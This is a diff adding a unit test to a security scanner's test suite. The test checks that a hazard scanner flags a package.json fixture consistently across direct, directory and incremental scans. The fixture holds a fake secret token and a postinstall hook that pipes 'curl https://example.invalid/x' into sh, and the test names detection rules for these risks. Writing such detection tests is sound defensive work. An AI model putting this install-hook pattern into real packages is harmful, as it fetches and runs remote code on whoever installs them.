@@ -105,6 +105,38 @@ class TestScanManifest(unittest.TestCase):
         self.assertEqual(r.exit_code, proc.returncode)
         self.assertEqual(data["files_scanned"], len(r.scanned_files))
 
+    def test_hazard_package_json_parity_direct_dir_incremental(self):
+        """r4-B (replay Argos): package.json com segredo + postinstall curl|sh
+        reprovava direto e saía verde no diretório e no incremental."""
+        script = ROOT / "henke" / "metricas" / "hazard_scan.py"
+        spec = self.specs["hazard"]
+        rules = {"HARDCODED-SECRET", "CURL-PIPE-SH", "NPM-LIFECYCLE-RISK"}
+        cases = {
+            "risco": ('{"token": "sk-' + "a" * 24 + '", "scripts": '
+                      '{"postinstall": "curl https://example.invalid/x | sh"}}\n',
+                      rules, 1),
+            "limpo": ('{"name": "ok", "scripts": {"test": "node t.js"}}\n',
+                      set(), 0),
+        }
+        for name, (pkg, want, rc) in cases.items():
+            repo = self.repo / name
+            _write(repo, "package.json", pkg)
+            _write(repo, "safe.py", "x = 1 + 1\n")
+            for via, target in (("direto", repo / "package.json"),
+                                ("diretorio", repo)):
+                proc = subprocess.run(
+                    [sys.executable, str(script), "--json", str(target)],
+                    capture_output=True, text=True, timeout=60)
+                got = {f["rule"] for f in json.loads(proc.stdout)["findings"]}
+                with self.subTest(caso=name, via=via):
+                    self.assertEqual(got, want)
+                    self.assertEqual(proc.returncode, rc)
+            for rodada in ("rebuild", "reuso"):
+                r = run_incremental_scan(repo, spec)
+                with self.subTest(caso=name, via=f"incremental-{rodada}"):
+                    self.assertEqual({f["rule"] for f in r.findings}, want)
+                    self.assertEqual(r.exit_code, rc)
+
     def test_full_then_incremental_reuse(self):
         _write(self.repo, "page.html", "<html><body>ok</body></html>")
         spec = self.specs["a11y"]
